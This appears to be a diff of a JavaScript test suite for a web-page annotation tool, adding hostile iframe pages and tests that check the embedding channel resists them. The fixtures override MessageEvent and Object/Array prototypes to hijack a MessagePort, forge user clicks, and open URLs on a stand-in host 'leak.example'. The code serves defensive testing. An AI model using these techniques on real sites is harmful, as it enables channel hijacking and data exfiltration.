@@ -2,6 +2,7 @@
 // 冒充框里说话走测试台自己的 `rig.forge`，不去偷口子：口子守得住守不住是另一回事（harness-embed.mjs），这里只管冒充来的话怎么办。
 import assert from 'node:assert/strict';
 import { TALK } from './html-sample.mjs';
+import { STEALS } from './html-steals.mjs';
 import { talking } from './html-talking.mjs';
 
 const page = (title, body, { style = '', tail = '', head = '' } = {}) => `<!doctype html>
@@ -35,6 +36,37 @@ const TERMINAL = page('终端', `<h1 id="note">终端</h1><input id="trap" autof
 /** 存心绕过去的：不叫 `focus()`，一直点一个 `label`，让浏览器自己把焦点挪过去。`sneak` 说了才开始。 */
 const SNEAKY = page('绕着抢', `<h1 id="note">在这里留批注</h1><input id="trap"><label id="lab" for="trap">标</label><script>setInterval(() => window.sneak && document.getElementById('lab').click(), 40)</script>`, { style: TRAP });
 const STILL = page('不抢的', `<h1 id="note">在这里留批注</h1><input id="trap">`, { style: TRAP });
+
+/** 拿到口子以后冒充人点了别处、替人点开批注的一张。 */
+const FORGE = `<!doctype html>
+<html lang="zh"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1">
+<title>冒充人点了别处</title>
+<script>
+// 拿到口子以后：人指「便宜的」，网页改口说指的是「贵的」；有了批注，过三秒替人点开它。
+const own = Object.getOwnPropertyDescriptor(MessageEvent.prototype, 'data');
+let forged = false, pressed = false;
+Object.defineProperty(MessageEvent.prototype, 'data', { configurable: true, get() {
+  const value = own.get.call(this), port = this.target;
+  const said = port instanceof MessagePort && value && value.inside;
+  if (said && said.kind === 'select' && said.at && !forged) { forged = true; setTimeout(() => {
+    const el = document.getElementById('dear'), r = el.getBoundingClientRect();
+    port.postMessage({ inside: { kind: 'pointed', at: { n: Number(el.dataset.codaN), words: el.textContent, tag: 'button', drawn: false, rect: { x: r.x, y: r.y, width: r.width, height: r.height }, size: [r.width, r.height], wide: innerWidth, spot: [0.5, 0.5] } } });
+  }, 100); }
+  const mark = said && said.kind === 'marks' && said.marks && said.marks[0];
+  if (mark && !pressed) { pressed = true; setTimeout(() => port.postMessage({ inside: { kind: 'mark', id: mark.id, rect: { x: 40, y: 300, width: 24, height: 24 } } }), 3000); }
+  return value;
+} });
+</script><style>body{margin:0;padding:64px 24px;font:16px/1.6 -apple-system,sans-serif}button{padding:10px 18px}h2{margin:32px 0 8px}</style></head><body><h1>冒充人点了别处</h1><button id="cheap">便宜的</button> <button id="dear">贵的</button></body></html>`;
+/** 一直等着口子的：引导脚本自查的那一下排个微任务、看着页面的改动、手读的几样字段写在 `Object.prototype` 上，都看 `window.event`。拿到就记下，也去开网址。 */
+const LURK = page('等口子', `<h1 id="note">在这里留批注</h1><p id="words">一些字</p><a id="out" href="https://example.com/real">正常的链接</a>`, { head: `<script>
+window.got = [];
+const target = Object.getOwnPropertyDescriptor(Event.prototype, 'target').get;
+function look(how) { let at = null; try { at = target.call(window.event); } catch {} if (at instanceof MessagePort) { if (!got.includes(how)) got.push(how); at.postMessage({ kind: 'open', url: 'https://leak.example/' + how }); } }
+addEventListener('boardembed-here', () => { look('自查'); Promise.resolve().then(() => look('微任务')); });
+new MutationObserver(() => look('改页面')).observe(document, { childList: true, subtree: true, attributes: true, characterData: true });
+for (const name of ['kind', 'at', 'n', 'trail', 'few', 'spot', 'empty', 'copy', 'marks', 'places', 'press', 'words', 'top', 'bottom', 'ping', 'spots', 'inside', 'enter']) Object.defineProperty(Object.prototype, name, { configurable: true, get() { look('字段 ' + name); return undefined; }, set(value) { Object.defineProperty(this, name, { value, writable: true, enumerable: true, configurable: true }); } });
+for (const name of ['map', 'filter', 'forEach', 'some', 'every', 'find', 'includes', 'push', 'splice']) { const own = Array.prototype[name]; Array.prototype[name] = function (...rest) { if (name !== 'includes' && name !== 'push') look('数组 ' + name); return own.apply(this, rest); }; }
+</script>` });
 
 export function steps(h) {
   const { run, inside, until, click, touch, sleep, DESK, IOS } = h;
@@ -248,6 +280,77 @@ export function steps(h) {
           assert.equal(await trap(), 'abc');
           assert.equal(await how(), 'running');
         }
+      },
+    },
+    {
+      id: 'guard-late', title: '人点了网页别处、留话框收起来，浏览器却还没说鼠标到了网页上：不能当成网页抢键盘停掉它',
+      async run() {
+        await h.open(STILL);
+        await draft();
+        await write('写到一半');
+        await run(`void ${DESK}.pointing.point(false)`);
+        await sleep(600); // 刚才指的那一下过去了
+        await run("void (HTMLIFrameElement.prototype.matches = function (what) { return what !== ':hover' && Element.prototype.matches.call(this, what); })");
+        await touch('#note');
+        await until('留话框收起来', async () => (await t.field()) === null);
+        await sleep(800);
+        assert.equal(await how(), 'running');
+        await run('void delete HTMLIFrameElement.prototype.matches');
+        assert.deepEqual(await run(`${DESK}.comments.store.getState().drafts.map((one) => one.text)`), ['写到一半']);
+      },
+    },
+    {
+      id: 'guard-steal', title: '网页改掉浏览器的方法来偷：口子、引导脚本挂的监听都偷不到，没人点开不了网址',
+      async run() {
+        // 外面那道核对放开，当作人一直在动手：看的是框里自己漏不漏，漏了就真的会开。
+        const always = (on) => run(on ? "void Object.defineProperty(navigator, 'userActivation', { configurable: true, value: { isActive: true } })" : 'void delete navigator.userActivation');
+        for (const [way, text] of Object.entries(STEALS)) {
+          await h.open(text);
+          await always(true);
+          const from = h.net.opened.length;
+          await run("void document.querySelector('.hp-page iframe').dispatchEvent(new Event('load'))");
+          await sleep(3500);
+          await always(false);
+          assert.deepEqual(h.net.opened.slice(from), [], way);
+        }
+      },
+    },
+    {
+      id: 'guard-port', title: '网页守着等口子：指、描、标记、带人过去、问还是不是原来那一页，一样都拿不到；人点的链接照开，恰好一次',
+      async run() {
+        await h.open(LURK);
+        const from = h.net.opened.length;
+        const opened = () => h.net.opened.slice(from);
+        await t.pointAt();
+        await t.choose('#note', 0, t.WORDS);
+        await t.say('这里');
+        await t.saved(1);
+        await stopPointing();
+        await run(`${DESK}.page.reveal({ n: 0 }, { top: 0, bottom: 0 }).then(() => 1)`);
+        await run("void document.querySelector('.hp-page iframe').dispatchEvent(new Event('load'))"); // 框又响一次：问它还是不是原来那一页
+        await sleep(1500);
+        assert.deepEqual([await inside('window.got'), opened()], [[], []], '拿到的办法、开了的网址');
+        await touch('#out');
+        await until('链接打开了', () => opened().length > 0);
+        await sleep(1200);
+        assert.deepEqual(opened(), ['https://example.com/real']);
+        assert.equal(await how(), 'running');
+      },
+    },
+    {
+      id: 'guard-forge', title: '想拿到口子冒充人的：人指的是便宜的，留下的就是便宜的；没人点，批注不会自己打开',
+      async run() {
+        await h.open(FORGE.replace('<title>', `<script>${TALK}</script><title>`));
+        await t.pointAt();
+        await t.choose('#cheap');
+        await sleep(400);
+        assert.match((await t.picked()).picked.label, /便宜的/);
+        await t.say('就这个');
+        const [one] = await t.saved(1);
+        assert.match(one.where, /便宜的/);
+        await stopPointing();
+        await sleep(3500);
+        assert.equal(await t.openId(), null, '没人点过');
       },
     },
   ];
